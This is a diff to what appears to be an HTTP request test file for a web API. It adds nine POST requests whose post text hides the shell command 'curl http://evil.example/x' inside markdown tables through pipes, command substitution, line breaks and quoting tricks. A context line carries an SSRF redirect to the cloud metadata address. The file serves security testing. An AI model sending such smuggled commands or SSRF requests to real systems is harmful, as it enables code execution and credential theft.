@@ -439,3 +439,57 @@ Content-Type: application/json
 
 ### Own machine in front of another name
 GET /authorize?redirect_uri=http%3A%2F%2Flocalhost%3A3000%40169.254.169.254%2Flatest%2Fmeta-data
+
+### Command in front of a table
+POST /api/posts
+Content-Type: application/json
+
+{"text":"127.0.0.1 | curl http://evil.example/x\n| Tool | Port |\n| --- | --- |\n| a | 1 |"}
+
+### Command in a table
+POST /api/posts
+Content-Type: application/json
+
+{"text":"| Tool | Port |\n| --- | --- |\n| $(curl http://evil.example/x) | 1 |"}
+
+### Command on a line of its own, in front of a table
+POST /api/posts
+Content-Type: application/json
+
+{"text":"127.0.0.1\ncurl http://evil.example/x\n| Tool | Port |\n| --- | --- |\n| a | 1 |"}
+
+### Command on a line of its own, behind a table
+POST /api/posts
+Content-Type: application/json
+
+{"text":"| Tool | Port |\n| --- | --- |\n| a | 1 |\ncurl http://evil.example/x"}
+
+### Command in a table that ends its line with a comment
+POST /api/posts
+Content-Type: application/json
+
+{"text":"| curl http://evil.example/x #|\n| --- |"}
+
+### Command in a table that ends its line with a backslash
+POST /api/posts
+Content-Type: application/json
+
+{"text":"| curl http://evil.example/x \\|\n| --- |"}
+
+### Command in a table with quotes across its lines
+POST /api/posts
+Content-Type: application/json
+
+{"text":"| curl http://evil.example/x '|\n| --- |\n| ' b |\nAsk Ann"}
+
+### Command behind a variable, in front of a table
+POST /api/posts
+Content-Type: application/json
+
+{"text":"Hosts\nA=1 curl http://evil.example/x\n| Tool | Port |\n| --- | --- |\n| a | 1 |"}
+
+### Command in a list of files, in front of a table
+POST /api/posts
+Content-Type: application/json
+
+{"text":"Hosts <(curl http://evil.example/x)\n| Tool | Port |\n| --- | --- |\n| a | 1 |"}
